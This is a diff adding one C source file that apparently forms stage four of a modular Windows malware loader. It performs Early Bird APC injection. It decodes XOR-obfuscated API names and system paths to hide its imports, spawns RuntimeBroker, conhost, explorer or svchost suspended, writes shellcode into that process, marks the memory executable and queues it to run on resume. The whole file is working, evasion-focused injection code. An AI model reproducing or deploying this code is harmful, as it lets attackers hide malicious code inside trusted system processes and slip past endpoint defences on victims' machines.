@@ -1,0 +1,144 @@
+// Slot 4: Early Bird APC Injection
+// Create suspended process, queue APC to primary thread, then resume.
+// Memory ops routed through ctx-> primitives (alloc_buffer/write_buffer/
+// protect_buffer/free_buffer) so Slot 3 indirect syscalls apply end-to-end.
+// Compatibility Note: Early Bird APC injection relies on the early thread initialization
+// alertable state (NtTestAlert in LdrInitializeThunk before main code execution).
+// Supported across standard Windows 7, 8, 10, and Windows 11 environments.
+
+void run_stage_4(PayloadContext* ctx) {
+    DBG("[STAGE_4: Early Bird APC Injection]\n");
+
+#if HAS_SHELLCODE
+    if (!ctx->ready) {
+        DBG("[DEBUG] Shellcode not ready from Slot 1\n");
+        return;
+    }
+    unsigned char* shellcode = ctx->shellcode;
+    size_t shellcode_size = ctx->shellcode_size;
+
+    // Resolve sensitive APIs dynamically (no IAT entries):
+    // kernel32!CreateProcessA / QueueUserAPC / ResumeThread / TerminateProcess
+    typedef BOOL (WINAPI* pfn_cpa)(LPCSTR, LPSTR, LPSECURITY_ATTRIBUTES, LPSECURITY_ATTRIBUTES, BOOL, DWORD, LPVOID, LPCSTR, LPSTARTUPINFOA, LPPROCESS_INFORMATION);
+    typedef DWORD (WINAPI* pfn_quapc)(PAPCFUNC, HANDLE, ULONG_PTR);
+    typedef DWORD (WINAPI* pfn_rest)(HANDLE);
+    typedef BOOL (WINAPI* pfn_tpro)(HANDLE, UINT);
+    const unsigned char enc_k32[]   = { 0x30, 0x3e, 0x29, 0x35, 0x3e, 0x37, 0x68, 0x69, 0x75, 0x3f, 0x37, 0x37 };
+    const unsigned char enc_cpa[]   = { 0x18, 0x29, 0x3e, 0x3a, 0x2f, 0x3e, 0x0b, 0x29, 0x34, 0x38, 0x3e, 0x28, 0x28, 0x1a };
+    const unsigned char enc_quapc[] = { 0x0a, 0x2e, 0x3e, 0x2e, 0x3e, 0x0e, 0x28, 0x3e, 0x29, 0x1a, 0x0b, 0x18 };
+    const unsigned char enc_rest[]  = { 0x09, 0x3e, 0x28, 0x2e, 0x36, 0x3e, 0x0f, 0x33, 0x29, 0x3e, 0x3a, 0x3f };
+    const unsigned char enc_tpro[]  = { 0x0f, 0x3e, 0x29, 0x36, 0x32, 0x35, 0x3a, 0x2f, 0x3e, 0x0b, 0x29, 0x34, 0x38, 0x3e, 0x28, 0x28 };
+    HMODULE hK32 = resolve_module_handle(enc_k32, sizeof(enc_k32));
+    pfn_cpa   fnCreateProcess = (pfn_cpa)resolve_api_from_module(hK32, enc_cpa,   sizeof(enc_cpa));
+    pfn_quapc fnQueueApc      = (pfn_quapc)resolve_api_from_module(hK32, enc_quapc, sizeof(enc_quapc));
+    pfn_rest  fnResume        = (pfn_rest)resolve_api_from_module(hK32, enc_rest,  sizeof(enc_rest));
+    pfn_tpro  fnTerminate     = (pfn_tpro)resolve_api_from_module(hK32, enc_tpro,  sizeof(enc_tpro));
+    if (!fnCreateProcess || !fnQueueApc || !fnResume) {
+        DBG("[DEBUG] API resolution failed\n");
+        return;
+    }
+    #define TerminateProcess_fn(h, c) (fnTerminate ? fnTerminate((h), (c)) : (TerminateProcess((h), (c))))
+
+    // Create suspended process (primary thread will be alertable on resume)
+    STARTUPINFOA si = {sizeof(si)};
+    PROCESS_INFORMATION pi;
+
+    // Fallback process paths - XOR 0x5B encoded (Bảng D)
+    static const unsigned char enc_p_rtbroker[] = { 0x18, 0x61, 0x07, 0x0c, 0x32, 0x35, 0x3f, 0x34, 0x2c, 0x28, 0x07, 0x08, 0x22, 0x28, 0x2f, 0x3e, 0x36, 0x68, 0x69, 0x07, 0x09, 0x2e, 0x35, 0x2f, 0x32, 0x36, 0x3e, 0x19, 0x29, 0x34, 0x30, 0x3e, 0x29, 0x75, 0x3e, 0x23, 0x3e }; // C:\Windows\System32\RuntimeBroker.exe
+    static const unsigned char enc_p_conhost[]  = { 0x18, 0x61, 0x07, 0x0c, 0x32, 0x35, 0x3f, 0x34, 0x2c, 0x28, 0x07, 0x08, 0x22, 0x28, 0x2f, 0x3e, 0x36, 0x68, 0x69, 0x07, 0x38, 0x34, 0x35, 0x33, 0x34, 0x28, 0x2f, 0x75, 0x3e, 0x23, 0x3e }; // C:\Windows\System32\conhost.exe
+    static const unsigned char enc_p_explorer[] = { 0x18, 0x61, 0x07, 0x0c, 0x32, 0x35, 0x3f, 0x34, 0x2c, 0x28, 0x07, 0x3e, 0x23, 0x2b, 0x37, 0x34, 0x29, 0x3e, 0x29, 0x75, 0x3e, 0x23, 0x3e }; // C:\Windows\explorer.exe
+    static const unsigned char enc_p_svchost[]  = { 0x18, 0x61, 0x07, 0x0c, 0x32, 0x35, 0x3f, 0x34, 0x2c, 0x28, 0x07, 0x08, 0x22, 0x28, 0x2f, 0x3e, 0x36, 0x68, 0x69, 0x07, 0x28, 0x2d, 0x38, 0x33, 0x34, 0x28, 0x2f, 0x75, 0x3e, 0x23, 0x3e }; // C:\Windows\System32\svchost.exe
+
+    static char path_buf[4][MAX_PATH];
+    decode_str_simple(path_buf[0], enc_p_rtbroker, sizeof(enc_p_rtbroker), 0x5B);
+    decode_str_simple(path_buf[1], enc_p_conhost,  sizeof(enc_p_conhost),  0x5B);
+    decode_str_simple(path_buf[2], enc_p_explorer, sizeof(enc_p_explorer), 0x5B);
+    decode_str_simple(path_buf[3], enc_p_svchost,  sizeof(enc_p_svchost),  0x5B);
+    const char* candidates[] = { path_buf[0], path_buf[1], path_buf[2], path_buf[3] };
+
+    BOOL created = FALSE;
+    for (int i = 0; i < 4; i++) {
+        if (GetFileAttributesA(candidates[i]) == INVALID_FILE_ATTRIBUTES) {
+            DBG("[DEBUG] Candidate not found: %s\n", candidates[i]);
+            continue;
+        }
+
+        char cmdline[MAX_PATH];
+        strncpy(cmdline, candidates[i], sizeof(cmdline) - 1);
+        cmdline[sizeof(cmdline) - 1] = '\0';
+
+        if (fnCreateProcess(NULL, cmdline, NULL, NULL, FALSE, CREATE_SUSPENDED, NULL, NULL, &si, &pi)) {
+            DBG("[DEBUG] Suspended process created: %s (PID: %lu)\n", candidates[i], pi.dwProcessId);
+            created = TRUE;
+            break;
+        } else {
+            DBG("[DEBUG] CreateProcess failed for %s: %lu\n", candidates[i], GetLastError());
+        }
+    }
+
+    if (!created) {
+        DBG("[DEBUG] CreateProcess failed for all candidates\n");
+        return;
+    }
+
+    DBG("[DEBUG] Suspended process created (PID: %lu)\n", pi.dwProcessId);
+
+    // Step 1: Allocate remote memory RW via ctx primitive (syscall-aware)
+    LPVOID remoteMemory = ctx->alloc_buffer(pi.hProcess, shellcode_size, PAGE_READWRITE);
+    if (!remoteMemory) {
+        DBG("[DEBUG] alloc_buffer failed: %lu\n", GetLastError());
+        TerminateProcess_fn(pi.hProcess, 1);
+        CloseHandle(pi.hThread);
+        CloseHandle(pi.hProcess);
+        return;
+    }
+
+    // Step 2: Write shellcode via ctx primitive
+    if (!ctx->write_buffer(pi.hProcess, remoteMemory, shellcode, shellcode_size)) {
+        DBG("[DEBUG] write_buffer failed: %lu\n", GetLastError());
+        if (ctx->free_buffer) ctx->free_buffer(pi.hProcess, remoteMemory);
+        TerminateProcess_fn(pi.hProcess, 1);
+        CloseHandle(pi.hThread);
+        CloseHandle(pi.hProcess);
+        return;
+    }
+
+    DBG("[DEBUG] Shellcode written (%zu bytes)\n", shellcode_size);
+
+    // Step 3: RW -> RX transition (W^X)
+    DWORD oldProtect = 0;
+    if (!ctx->protect_buffer(pi.hProcess, remoteMemory, shellcode_size, PAGE_EXECUTE_READ, &oldProtect)) {
+        DBG("[DEBUG] protect_buffer failed: %lu\n", GetLastError());
+        if (ctx->free_buffer) ctx->free_buffer(pi.hProcess, remoteMemory);
+        TerminateProcess_fn(pi.hProcess, 1);
+        CloseHandle(pi.hThread);
+        CloseHandle(pi.hProcess);
+        return;
+    }
+
+    // Step 4: Queue APC to primary thread (will execute on resume)
+    if (fnQueueApc((PAPCFUNC)remoteMemory, pi.hThread, 0)) {
+        DBG("[DEBUG] APC queued to primary thread\n");
+        if (fnResume(pi.hThread) == (DWORD)-1) {
+            DBG("[R_FAIL:%lu]\n", GetLastError());
+            TerminateProcess_fn(pi.hProcess, 1);
+            CloseHandle(pi.hThread);
+            CloseHandle(pi.hProcess);
+            return;
+        }
+        DBG("[DEBUG] Process resumed - waiting briefly for APC dispatch\n");
+        WaitForSingleObject(pi.hProcess, 1000);
+        ctx->stage_4_ok = true;
+    } else {
+        DBG("[QU_FAIL:%lu]\n", GetLastError());
+        if (ctx->free_buffer) ctx->free_buffer(pi.hProcess, remoteMemory);
+        TerminateProcess_fn(pi.hProcess, 1);
+    }
+
+    CloseHandle(pi.hThread);
+    CloseHandle(pi.hProcess);
+#else
+    DBG("[STAGE_4: No shellcode to inject - pipeline smoke test mode]\n");
+    ctx->stage_4_ok = true;
+#endif
+}
